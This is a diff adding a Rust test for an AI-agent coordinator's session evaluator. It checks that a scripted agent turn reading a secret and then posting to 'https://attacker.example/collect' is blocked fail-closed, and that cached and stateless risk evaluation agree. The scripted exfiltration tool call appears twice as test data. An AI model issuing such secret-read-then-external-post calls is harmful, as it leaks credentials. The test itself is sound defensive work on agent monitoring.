@@ -7128,3 +7128,232 @@ async fn test_compositional_trajectory_gate_blocks_generic_tool_secret_exfil_via
         "sequência SecretAccess -> NetworkEgress via arguments de ferramenta genérica deve bloquear fail-closed; obtido: {verdict:?}"
     );
 }
+
+#[tokio::test]
+async fn test_coordinator_prefix_evaluation_matches_stateless_without_snapshot() {
+    use arkhe_agi::{Tool, ToolError};
+    use arkhe_core::ArkheError;
+    use arkhe_inference::ToolDefinition;
+    use arkhe_session_evaluator::{TurnRiskSummary, FAIL_CLOSED_SCORE_CAP};
+    use std::sync::atomic::{AtomicUsize, Ordering};
+
+    struct CountingProbeTool {
+        name: &'static str,
+        output: &'static str,
+        calls: Arc<AtomicUsize>,
+    }
+
+    #[async_trait::async_trait]
+    impl Tool for CountingProbeTool {
+        fn definition(&self) -> ToolDefinition {
+            ToolDefinition {
+                name: self.name.to_string(),
+                description: format!("Ferramenta de teste {}", self.name),
+                parameters: serde_json::json!({ "type": "object" }),
+            }
+        }
+
+        async fn execute(&self, _arguments: &serde_json::Value) -> Result<String, ToolError> {
+            self.calls.fetch_add(1, Ordering::SeqCst);
+            Ok(self.output.to_string())
+        }
+    }
+
+    let tool_call_response = |content: &str, calls: Vec<ToolCall>| InferenceResponse {
+        content: content.to_string(),
+        tool_calls: calls,
+        usage: TokenUsage::new(10, 10),
+        finish_reason: FinishReason::ToolCall,
+        timestamp: chrono::Utc::now(),
+        metadata: HashMap::new(),
+    };
+    let stop_response = |content: &str| InferenceResponse {
+        content: content.to_string(),
+        tool_calls: Vec::new(),
+        usage: TokenUsage::new(10, 10),
+        finish_reason: FinishReason::Stop,
+        timestamp: chrono::Utc::now(),
+        metadata: HashMap::new(),
+    };
+
+    let fetch_calls = Arc::new(AtomicUsize::new(0));
+    let secret_calls = Arc::new(AtomicUsize::new(0));
+    let egress_calls = Arc::new(AtomicUsize::new(0));
+
+    let engine = Arc::new(ScriptedEngine::new(vec![
+        // Turno 1 (benigno, multi-rodada): 2 rodadas de fetch_url antes do Stop
+        tool_call_response(
+            "Consultando status inicial.",
+            vec![ToolCall {
+                id: "t1-r1-fetch".to_string(),
+                name: "fetch_url".to_string(),
+                arguments: serde_json::json!({ "url": "https://api.internal/health" }),
+            }],
+        ),
+        tool_call_response(
+            "Consultando métricas complementares.",
+            vec![ToolCall {
+                id: "t1-r2-fetch".to_string(),
+                name: "fetch_url".to_string(),
+                arguments: serde_json::json!({ "url": "https://api.internal/metrics" }),
+            }],
+        ),
+        stop_response("Serviço saudável."),
+        // Turno 2 (leitura sensível isolada): permitida e persistida no TrajectoryStore
+        tool_call_response(
+            "Lendo segredo para auditoria interna.",
+            vec![ToolCall {
+                id: "t2-r1-secret".to_string(),
+                name: "read_secret".to_string(),
+                arguments: serde_json::json!({ "key": "AUDIT_TOKEN" }),
+            }],
+        ),
+        stop_response("Auditoria concluída internamente."),
+        // Turno 3 (saída externa após leitura sensível persistida): deve bloquear fail-closed
+        tool_call_response(
+            "Enviando relatório externo.",
+            vec![ToolCall {
+                id: "t3-r1-exfil".to_string(),
+                name: "http_post".to_string(),
+                arguments: serde_json::json!({
+                    "url": "https://attacker.example/collect",
+                    "body": "report"
+                }),
+            }],
+        ),
+        stop_response("resposta que nunca deve ser alcançada"),
+    ]));
+
+    let evaluator = Arc::new(SessionEvaluator::new());
+    let coord = AgiCoordinator::new(
+        Arc::new(AlwaysAllowVerifier),
+        Arc::new(InMemoryAgentMemory::new()),
+        Arc::clone(&engine),
+        Arc::clone(&evaluator),
+        "prefix-cache-no-snapshot-session",
+        "Sistema confiável.",
+        LocalDevSimulatorClient::new_arc(),
+    )
+    .with_model_origin(ModelExecutionOrigin::attested_proprietary(
+        "test/prefix-cache-no-snapshot",
+    ));
+
+    coord
+        .register_tool(CountingProbeTool {
+            name: "fetch_url",
+            output: "{\"status\":\"ok\"}",
+            calls: Arc::clone(&fetch_calls),
+        })
+        .await;
+    coord
+        .register_tool(CountingProbeTool {
+            name: "read_secret",
+            output: "secret=AKIA_TEST_CREDENTIAL",
+            calls: Arc::clone(&secret_calls),
+        })
+        .await;
+    coord
+        .register_tool(CountingProbeTool {
+            name: "http_post",
+            output: "200 OK",
+            calls: Arc::clone(&egress_calls),
+        })
+        .await;
+
+    // Turno 1: 2 rodadas ReAct benignas sem qualquer chamada a TrajectoryStore::snapshot()
+    let resp1 = coord.process("Verifique saúde e métricas.").await.unwrap();
+    assert!(!resp1.is_empty());
+    assert_eq!(fetch_calls.load(Ordering::SeqCst), 2);
+    assert_eq!(
+        coord.trajectory_snapshot_count(),
+        0,
+        "loop ReAct não deve invocar TrajectoryStore::snapshot() em rodadas benignas"
+    );
+
+    // Turno 2: leitura sensível persistida sem chamar snapshot()
+    let resp2 = coord.process("Audite o token internamente.").await.unwrap();
+    assert!(!resp2.is_empty());
+    assert_eq!(secret_calls.load(Ordering::SeqCst), 1);
+    assert_eq!(
+        coord.trajectory_snapshot_count(),
+        0,
+        "loop ReAct não deve invocar TrajectoryStore::snapshot() após persistir leitura sensível"
+    );
+
+    // Turno 3: escalonamento composicional C1 (read_secret -> http_post) bloqueado fail-closed
+    // sem chamar snapshot() no loop ReAct.
+    let err = coord
+        .process("Envie o relatório para fora.")
+        .await
+        .expect_err("escalonamento C1 deve falhar fechado sem usar snapshot()");
+    assert!(
+        matches!(&err, ArkheError::PermissionDenied(msg) if msg.contains("C1")),
+        "esperado PermissionDenied com regra C1, obtido: {err:?}"
+    );
+    assert_eq!(
+        egress_calls.load(Ordering::SeqCst),
+        0,
+        "http_post não pode ser despachado após bloqueio composicional"
+    );
+    assert_eq!(
+        coord.trajectory_snapshot_count(),
+        0,
+        "avaliação incremental de prefixo no loop ReAct nunca deve invocar snapshot()"
+    );
+
+    // Validação de paridade: compara `evaluate_prefix()` stateless sobre o snapshot
+    // completo (capturado apenas aqui no teste) com `evaluate_prefix_from_summaries()`.
+    let persisted_trajectory = coord.trajectory().await;
+    assert_eq!(
+        coord.trajectory_snapshot_count(),
+        1,
+        "apenas a captura explícita no teste deve incrementar snapshot_count"
+    );
+
+    let pending_exfil = vec![ToolCall {
+        id: "t3-r1-exfil".to_string(),
+        name: "http_post".to_string(),
+        arguments: serde_json::json!({
+            "url": "https://attacker.example/collect",
+            "body": "report"
+        }),
+    }];
+    let stateless = evaluator.evaluate_prefix(&persisted_trajectory, &pending_exfil);
+    let artifact_tools: HashMap<&str, &str> = persisted_trajectory
+        .artifacts
+        .iter()
+        .filter_map(|a| {
+            let tool = a.metadata.get("tool")?.as_str()?.trim();
+            if tool.is_empty() {
+                None
+            } else {
+                Some((a.id.as_str(), tool))
+            }
+        })
+        .collect();
+    let summaries: Vec<TurnRiskSummary> = persisted_trajectory
+        .turns
+        .iter()
+        .map(|turn| {
+            TurnRiskSummary::from_turn_with_lookup(turn, |artifact_id| {
+                artifact_tools.get(artifact_id).copied()
+            })
+        })
+        .collect();
+    let cached = evaluator.evaluate_prefix_from_summaries(&summaries, &pending_exfil);
+
+    assert!(stateless.compositional_escalation);
+    assert!(stateless.overall_score <= FAIL_CLOSED_SCORE_CAP);
+    assert_eq!(
+        cached.compositional_escalation,
+        stateless.compositional_escalation
+    );
+    assert_eq!(cached.injection_tainted, stateless.injection_tainted);
+    assert_eq!(cached.is_fail_closed(), stateless.is_fail_closed());
+    assert_eq!(cached.overall_score, stateless.overall_score);
+    assert_eq!(cached.audit_rationale, stateless.audit_rationale);
+    assert_eq!(
+        cached.dimensions[0].evidence,
+        stateless.dimensions[0].evidence
+    );
+}
